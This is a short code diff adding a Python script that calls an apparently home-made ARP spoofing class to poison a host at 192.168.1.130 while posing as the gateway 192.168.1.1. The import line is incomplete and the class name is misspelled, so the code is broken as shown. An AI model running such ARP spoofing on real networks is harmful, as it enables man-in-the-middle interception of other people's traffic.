@@ -1,0 +1,5 @@
+from main import
+
+abc=ArpSpoffer('192.168.1.130','192.168.1.1','etr0')
+abc.get_mac('192.168.1.1')
+abc.spoof('192.168.1.130')
